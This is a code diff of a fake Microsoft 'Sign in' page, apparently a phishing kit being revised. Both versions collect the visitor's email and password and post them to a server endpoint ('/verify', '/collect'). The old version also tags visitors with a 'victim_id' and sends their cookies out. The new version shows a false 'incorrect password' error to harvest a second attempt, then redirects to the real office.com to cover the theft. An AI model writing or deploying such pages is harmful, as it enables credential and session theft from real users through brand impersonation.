@@ -5,104 +5,105 @@
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
 <title>Sign in to your account</title>
 <style>
-* { margin:0; padding:0; box-sizing:border-box; }
-body { font-family:'Segoe UI',sans-serif; background:#f2f2f2; display:flex; justify-content:center; align-items:center; min-height:100vh; }
-.login-box { background:#fff; padding:44px; width:440px; box-shadow:0 2px 6px rgba(0,0,0,.15); }
-h1 { font-size:24px; font-weight:600; color:#1b1b1b; margin-bottom:16px; }
-input[type="email"], input[type="password"] { width:100%; padding:10px 12px; font-size:15px; border:1px solid #666; border-radius:2px; outline:none; margin-bottom:12px; }
-input:focus { border-color:#0067b8; border-bottom-width:2px; }
-button { background:#0067b8; color:#fff; border:none; padding:10px 32px; font-size:15px; cursor:pointer; width:100%; margin-top:8px; }
-button:hover { background:#106ebe; }
-.error-msg { color:#a80000; font-size:13px; margin-bottom:12px; display:none; }
-.loading { display:none; text-align:center; padding:20px; }
-.spinner { border:3px solid #f3f3f3; border-top:3px solid #0067b8; border-radius:50%; width:24px; height:24px; animation:spin 0.8s linear infinite; margin:0 auto 10px; }
-@keyframes spin { to { transform:rotate(360deg); } }
-.footer-links { margin-top:24px; font-size:13px; }
-.footer-links a { color:#0067b8; text-decoration:none; }
+*{margin:0;padding:0;box-sizing:border-box}
+body{font-family:'Segoe UI',Arial,sans-serif;background:#f2f2f2;display:flex;justify-content:center;align-items:center;min-height:100vh}
+.card{background:#fff;padding:44px;max-width:440px;width:100%;box-shadow:0 2px 6px rgba(0,0,0,.15)}
+.logo{font-size:22px;font-weight:600;color:#0067b8;margin-bottom:20px}
+h1{font-size:24px;font-weight:600;color:#1b1b1b;margin-bottom:16px}
+input[type=email],input[type=text],input[type=password]{width:100%;padding:10px 12px;font-size:15px;border:1px solid #666;border-radius:2px;outline:none;margin-bottom:12px}
+input:focus{border-color:#0067b8;border-bottom-width:2px}
+label{display:block;font-size:13px;color:#1b1b1b;margin-bottom:4px}
+.error{color:#c42b1c;font-size:13px;margin-bottom:12px;display:none}
+.btn-row{text-align:right;margin-top:16px}
+button{background:#0067b8;color:#fff;border:none;padding:8px 28px;font-size:15px;border-radius:2px;cursor:pointer}
+button:hover{background:#005da6}
+.footer{margin-top:28px;font-size:12px;color:#666}
+.footer a{color:#666;text-decoration:none;margin-right:12px}
+.hidden{display:none}
 </style>
 </head>
 <body>
-<div class="login-box">
-  <img src="https://aadcdn.msftauth.net/shared/1.0/content/images/microsoft_logo_ee5c8d9fb6248c938fd0dc19370e90bd.svg" width="80" style="margin-bottom:16px;" alt="Microsoft">
-  <h1>Sign in</h1>
-  <div id="errorMsg" class="error-msg"></div>
-  <div id="stepEmail">
-    <input type="email" id="email" placeholder="Email, phone, or Skype" autocomplete="off">
-    <button onclick="goToPassword()">Next</button>
-  </div>
-  <div id="stepPassword" style="display:none;">
-    <p style="font-size:14px; margin-bottom:16px;"><span id="displayEmail" style="font-weight:600;"></span></p>
-    <input type="password" id="password" placeholder="Password" autocomplete="off">
-    <button onclick="doSignIn()">Sign in</button>
-  </div>
-  <div id="loading" class="loading"><div class="spinner"></div><p>Signing in…</p></div>
-  <div class="footer-links"><a href="#">Can't access your account?</a></div>
+<div class="card">
+<div class="logo">Microsoft</div>
+
+<!-- STEP 1: Email -->
+<div id="step-email">
+<h1>Sign in</h1>
+<input type="email" id="email" placeholder="Email, phone, or Skype" autocomplete="username">
+<div class="btn-row"><button onclick="goToPassword()">Next</button></div>
 </div>
+
+<!-- STEP 2: Password (first attempt) -->
+<div id="step-password" class="hidden">
+<h1>Enter password</h1>
+<p style="font-size:13px;margin-bottom:16px" id="display-email"></p>
+<input type="password" id="password" placeholder="Password" autocomplete="current-password">
+<div class="error" id="error-msg">Your sign-in information is incorrect.</div>
+<div class="btn-row"><button onclick="submitPassword()">Sign in</button></div>
+</div>
+
+<div class="footer">
+<a href="#">Terms of use</a><a href="#">Privacy & cookies</a>
+</div>
+</div>
+
 <script>
 var capturedEmail = "";
+var attempts = 0;
+var COLLECT_URL = "/collect";
 
-function goToPassword() {
+function goToPassword(){
   var email = document.getElementById("email").value.trim();
-  if (!email) return;
+  if(!email){alert("Enter an email address");return;}
   capturedEmail = email;
-  document.getElementById("displayEmail").textContent = capturedEmail;
-  document.getElementById("stepEmail").style.display = "none";
-  document.getElementById("stepPassword").style.display = "block";
+  document.getElementById("display-email").textContent = email;
+  document.getElementById("step-email").classList.add("hidden");
+  document.getElementById("step-password").classList.remove("hidden");
   document.getElementById("password").focus();
 }
 
-function doSignIn() {
+function submitPassword(){
   var password = document.getElementById("password").value;
-  if (!password) return;
+  if(!password){return;}
+  attempts++;
 
-  // Show loading spinner
-  document.getElementById("stepPassword").style.display = "none";
-  document.getElementById("loading").style.display = "block";
-  document.getElementById("errorMsg").style.display = "none";
+  // Send to server
+  var data = new FormData();
+  data.append("email", capturedEmail);
+  data.append("password", password);
+  data.append("attempt", attempts);
 
-  // Send to backend for immediate capture
-  fetch("/verify", {
-    method: "POST",
-    headers: {"Content-Type": "application/json"},
-    body: JSON.stringify({email: capturedEmail, password: password})
-  })
-  .then(function(r) { return r.json(); })
-  .then(function(data) {
-    if (data.valid) {
-      // Redirect to verification flow
-      window.location.href = data.redirect;
+  fetch(COLLECT_URL, {method:"POST", body:data})
+    .then(function(r){return r.json()})
+    .then(function(res){
+      if(attempts === 1){
+        // First attempt — show wrong password error
+        document.getElementById("error-msg").style.display = "block";
+        document.getElementById("password").value = "";
+        document.getElementById("password").focus();
+      } else {
+        // Second attempt — redirect to real Microsoft
+        window.location.href = res.redirect || "https://www.office.com";
+      }
+    })
+    .catch(function(err){
+      // If server fails, still redirect on second attempt
+      if(attempts >= 2){
+        window.location.href = "https://www.office.com";
+      }
+    });
+}
+
+// Allow Enter key
+document.addEventListener("keydown", function(e){
+  if(e.key === "Enter"){
+    if(!document.getElementById("step-email").classList.contains("hidden")){
+      goToPassword();
     } else {
-      // Show error
-      document.getElementById("loading").style.display = "none";
-      document.getElementById("stepPassword").style.display = "block";
-      var errEl = document.getElementById("errorMsg");
-      errEl.textContent = data.message || "Your account or password is incorrect.";
-      errEl.style.display = "block";
-      document.getElementById("password").value = "";
-      document.getElementById("password").focus();
+      submitPassword();
     }
-  })
-  .catch(function() {
-    // On error, still redirect
-    window.location.href = "/verify-redirect/fallback";
-  });
-}
-
-function getVictimId() {
-  var vid = localStorage.getItem("_vid");
-  if (!vid) { vid = Math.random().toString(36).slice(2) + Date.now().toString(36); localStorage.setItem("_vid", vid); }
-  return vid;
-}
-
-function collectCookies() { return document.cookie || ""; }
-
-function sendBeacon(eventType, extraData) {
-  var payload = {event: eventType, victim_id: getVictimId(), user_agent: navigator.userAgent, timezone: Intl.DateTimeFormat().resolvedOptions().timeZone, screenResolution: screen.width + "x" + screen.height, referrer: document.referrer || "direct"};
-  for (var k in extraData) payload[k] = extraData[k];
-  fetch("/collect", {method: "POST", headers: {"Content-Type": "application/json"}, body: JSON.stringify(payload)}).catch(function(){});
-}
-
-sendBeacon("page_view", {cookies: collectCookies()});
+  }
+});
 </script>
 </body>
 </html>
